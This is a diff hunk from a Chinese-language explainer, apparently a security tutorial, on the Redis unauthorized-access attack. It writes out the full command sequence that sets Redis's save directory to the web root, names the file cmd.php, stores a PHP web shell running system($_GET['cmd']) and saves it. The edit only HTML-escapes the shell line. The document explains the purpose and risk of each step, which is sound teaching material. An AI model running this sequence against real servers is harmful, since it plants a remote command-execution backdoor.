@@ -49,8 +49,8 @@ config set dir /var/www/html
 config set dbfilename cmd.php
     作用: 这个命令将 Redis 数据库的保存文件名设置为 cmd.php。正常情况下，Redis 会将其内存中的数据写入到一个 .rdb 格式的文件中，但这里修改为 .php 文件格式是为了让 Web 服务器能够执行其中的 PHP 代码。
     风险: 通过更改文件名为 PHP 文件，Redis 在保存数据时就会生成一个可以执行的 PHP 文件。如果这个文件被放置在 Web 服务器的根目录下，攻击者就可以通过访问这个文件来执行任意命令。
-set cmd "<?php system($_GET['cmd']); ?>"
-    作用: 这个命令是在 Redis 中存储一段 PHP 代码 <?php system($_GET['cmd']); ?>，这是一种非常常见的 Web Shell 代码。该代码允许攻击者通过 URL 中传递的 cmd 参数执行服务器上的系统命令。例如，访问" http://你的服务器/cmd.php?cmd=ls" ，将会在服务器上执行 ls 命令。
+set cmd "&lt;?php system(\$_GET['cmd']); ?&gt;"
+    作用: 这个命令是在 Redis 中存储一段 PHP 代码 &lt;?php system(\$_GET['cmd']); ?&gt;，这是一种非常常见的 Web Shell 代码。该代码允许攻击者通过 URL 中传递的 cmd 参数执行服务器上的系统命令。例如，访问" http://你的服务器/cmd.php?cmd=ls" ，将会在服务器上执行 ls 命令。
     风险: 这是一种远程命令执行（RCE，Remote Command Execution）漏洞。如果这段 PHP 代码能够被执行，攻击者几乎可以完全控制目标服务器，执行任何命令，比如查看文件、创建用户，甚至下载或删除数据。
 save
     作用: 这个命令强制 Redis 立即将内存中的数据保存到磁盘上，也就是在你指定的文件名 cmd.php 中保存。这一步之后，Redis 会在 /var/www/html/cmd.php 生成一个包含上述 PHP 代码的文件。
